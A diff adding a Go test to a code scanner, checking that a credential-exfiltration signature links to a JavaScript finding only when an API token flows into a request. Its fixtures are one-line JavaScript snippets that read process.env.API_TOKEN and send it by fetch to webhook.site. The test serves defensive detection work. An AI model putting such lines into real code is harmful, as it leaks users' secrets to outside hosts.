@@ -78,3 +78,38 @@ func TestSignatureViewBudgetAndSeparation(t *testing.T) {
 		}
 	}
 }
+
+func TestSignatureCorrelationRequiresSameFlow(t *testing.T) {
+	config := scantest.DefaultConfig()
+	config.Scanner.Checks.YARA = true
+	scanner, err := scantest.New(config, t)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, tc := range []struct {
+		text string
+		want bool
+	}{
+		{`const x=process.env.API_TOKEN; fetch("https://webhook.site/test",{body:x});`, true},
+		{`const x=process.env.API_TOKEN; fetch("https://other.invalid",{body:x}); fetch("https://webhook.site/test",{body:"public"});`, false},
+		{`const x=process.env.API_TOKEN; fetch("https://other.invalid",{body:x,tag:"webhook.site"});`, false},
+		{`let x=process.env.API_TOKEN; x="public"; fetch("https://webhook.site/test",{body:x});`, false},
+	} {
+		r, err := scanner.ScanBytes(t.Context(), "flow.js", []byte(tc.text))
+		if err != nil {
+			t.Fatal(err)
+		}
+		linked, signature := "", ""
+		for _, f := range r.Findings {
+			if f.RuleID == "JS003" && len(f.SignatureLinks) > 0 {
+				linked = f.SignatureLinks[0].FindingID
+			}
+			if len(f.SignatureNames) == 1 && f.SignatureNames[0] == "agent_skill_credential_exfiltration_webhook" {
+				signature = f.ID
+			}
+		}
+		if signature == "" || (linked == signature) != tc.want {
+			t.Fatalf("want link %t: %+v %+v", tc.want, r.Findings, r.Signatures.Outcomes)
+		}
+	}
+}
